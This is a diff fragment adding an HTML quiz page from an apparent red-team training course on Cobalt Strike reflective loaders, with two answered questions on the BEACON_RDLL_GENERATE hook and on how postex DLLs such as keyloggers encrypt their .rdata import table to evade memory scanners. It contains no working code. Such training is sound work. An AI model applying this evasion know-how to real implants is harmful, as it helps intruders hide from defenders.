+<p>Q2: What Aggressor hook handles Beacon UDRL generation?</p>
+<label data-opt="0"><input type="radio" name="q7_1"> BEACON_RDLL_GENERATE</label>
+<label data-opt="1"><input type="radio" name="q7_1"> POSTEX_RDLL_GENERATE</label>
+<label data-opt="2"><input type="radio" name="q7_1"> BEACON_RDLL_SIZE</label>
+<label data-opt="3"><input type="radio" name="q7_1"> ARTIFACT_GENERATE</label>
+<div class="explain"><code>BEACON_RDLL_GENERATE</code> fires every time Cobalt Strike generates a Beacon payload. It receives the raw Beacon DLL bytes, architecture string, and filename hint. The Aggressor script loads the Beacon UDRL spec file and returns the Crystal Palace PIC output. <code>POSTEX_RDLL_GENERATE</code> handles postex DLL loading, <code>BEACON_RDLL_SIZE</code> reports the loader size, and <code>ARTIFACT_GENERATE</code> is a different hook for artifact packaging.</div>
+</div>
+
+<div class="quiz-q" data-correct="2">
+<p>Q3: Why does the postex loader track RDATA_SECTION instead of full ALLOCATED_MEMORY?</p>
+<label data-opt="0"><input type="radio" name="q7_2"> It doesn't need memory tracking at all</label>
+<label data-opt="1"><input type="radio" name="q7_2"> The parent Beacon already tracks all memory</label>
+<label data-opt="2"><input type="radio" name="q7_2"> Long-running postex DLLs need to obfuscate .rdata (containing the IAT) while idle</label>
+<label data-opt="3"><input type="radio" name="q7_2"> Crystal Palace doesn't support ALLOCATED_MEMORY for postex</label>
+<div class="explain">Long-running postex DLLs like keyloggers and screenshot loops persist in memory for extended periods. Their <code>.rdata</code> section contains the resolved Import Address Table (IAT), which holds function pointers that memory scanners can identify as evidence of a loaded PE. By tracking the <code>.rdata</code> section's start address, size, and IAT offset via the <code>RDATA_SECTION</code> structure, the postex DLL can XOR-encrypt its own <code>.rdata</code> while idle and decrypt it only when actively executing, similar to how the Beacon's sleep mask protects its own memory.</div>
+</div>
+
+<button class="quiz-btn" onclick="gradeQuiz('quiz7')">Check Answers</button>
+<div class="quiz-result"></div>
+</div>
+
+<div class="nav-btns">
+<a href="module6.html">&larr; Prev: Beacon User Data</a>
+<a class="primary" href="module8.html">Next: Extending Loaders &rarr;</a>
+</div>
+</main>
+
+<script src="../../../assets/course.js"></script>
+</body>
+</html>
